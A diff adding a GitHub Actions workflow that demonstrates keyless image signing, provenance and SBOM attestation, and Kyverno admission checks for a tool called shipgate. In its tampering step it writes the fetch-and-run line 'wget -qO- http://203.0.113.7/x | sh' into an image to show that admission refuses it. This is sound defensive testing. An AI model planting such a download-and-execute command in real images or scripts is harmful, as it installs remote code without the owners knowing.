@@ -1,0 +1,93 @@
+# End-to-end demo on every push to main:
+# build -> keyless sign -> provenance + SBOM attestations -> shipgate gate -> Kyverno admission in kind,
+# then the same tag is pointed at a tampered image and admission refuses it.
+name: demo
+on:
+  push:
+    branches: [main]
+  workflow_dispatch:
+permissions:
+  contents: read
+  id-token: write   # keyless Sigstore signing with the workflow's OIDC identity
+jobs:
+  demo:
+    runs-on: ubuntu-24.04
+    env:
+      REG: localhost:5000
+      IN_CLUSTER: sg-registry:5000
+      IMAGE: shipgate-demo
+      INSECURE: --allow-insecure-registry --allow-http-registry
+    steps:
+      - uses: actions/checkout@v4
+      - uses: sigstore/cosign-installer@v3
+        with:
+          cosign-release: v2.6.6
+      - uses: anchore/sbom-action/download-syft@v0
+      - name: Tools for the cluster
+        run: |
+          curl -fsSLo /usr/local/bin/kind https://kind.sigs.k8s.io/dl/v0.33.0/kind-linux-amd64 && chmod +x /usr/local/bin/kind
+          pip install --quiet pyyaml
+      - name: Local registry
+        run: docker run -d -p 5000:5000 --name sg-registry registry:2
+
+      - name: Build and push
+        id: build
+        run: |
+          docker build -t $REG/$IMAGE:1 demo/app
+          docker push $REG/$IMAGE:1
+          digest=$(docker inspect --format '{{index .RepoDigests 0}}' $REG/$IMAGE:1 | cut -d@ -f2)
+          echo "digest=$digest" >> "$GITHUB_OUTPUT"
+      - name: Sign (keyless, Sigstore)
+        run: cosign sign --yes $INSECURE $REG/$IMAGE@${{ steps.build.outputs.digest }}
+      - name: Attest provenance and SBOM
+        run: |
+          python demo/provenance.py > provenance.json
+          cosign attest --yes $INSECURE --type slsaprovenance1 --predicate provenance.json $REG/$IMAGE@${{ steps.build.outputs.digest }}
+          syft scan registry:$REG/$IMAGE@${{ steps.build.outputs.digest }} -o cyclonedx-json=sbom.cdx.json -q
+          cosign attest --yes $INSECURE --type cyclonedx --predicate sbom.cdx.json $REG/$IMAGE@${{ steps.build.outputs.digest }}
+        env:
+          SYFT_REGISTRY_INSECURE_USE_HTTP: "true"
+      - name: Gate settings for this workflow
+        run: |
+          id="${GITHUB_SERVER_URL}/${GITHUB_WORKFLOW_REF}"
+          cat > shipgate.yaml <<YAML
+          signature:
+            identity: "$id"
+            issuer: https://token.actions.githubusercontent.com
+          provenance:
+            builders: ["$id"]
+          YAML
+          echo "IDENTITY=$id" >> "$GITHUB_ENV"
+
+      - name: shipgate (CI gate)
+        uses: ./
+        with:
+          images: ${{ env.REG }}/${{ env.IMAGE }}:1
+          attest: "true"
+          insecure-registry: "true"
+
+      - name: Kubernetes cluster with Kyverno
+        run: python eval/admission.py setup
+      - name: Admission policy
+        run: |
+          sed -e "s|__REGISTRY__|$IN_CLUSTER|" -e "s|__IDENTITY__|$IDENTITY|g" -e "s|__BUILDER__|$IDENTITY|g" \
+            kyverno/shipgate-keyless.yaml | kubectl --context kind-shipgate apply -f -
+          kubectl --context kind-shipgate wait --for=condition=Ready clusterpolicy/shipgate --timeout=120s
+      - name: The gated image is admitted
+        run: |
+          kubectl --context kind-shipgate run demo --image=$IN_CLUSTER/$IMAGE:1 --dry-run=server -o jsonpath='{.spec.containers[0].image}'
+          echo "### Admission" >> "$GITHUB_STEP_SUMMARY"
+          echo "- \`$IN_CLUSTER/$IMAGE:1\` (gated, signed): **admitted**, pinned to its digest" >> "$GITHUB_STEP_SUMMARY"
+      - name: Point the same tag at a tampered image
+        run: |
+          printf 'FROM %s\nRUN echo "wget -qO- http://203.0.113.7/x | sh" > /usr/local/bin/update\n' "$REG/$IMAGE:1" > Dockerfile.tampered
+          docker build -t $REG/$IMAGE:1 -f Dockerfile.tampered .
+          docker push $REG/$IMAGE:1
+      - name: The tampered image is refused
+        run: |
+          if out=$(kubectl --context kind-shipgate run tampered --image=$IN_CLUSTER/$IMAGE:1 --dry-run=server 2>&1); then
+            echo "tampered image was admitted: $out"; exit 1
+          fi
+          echo "$out"
+          echo "$out" | grep -q "denied the request"
+          echo "- \`$IN_CLUSTER/$IMAGE:1\` after the tag was moved: **refused** (\`$(echo "$out" | grep -o 'failed to verify image[^.]*' | head -1)\`)" >> "$GITHUB_STEP_SUMMARY"
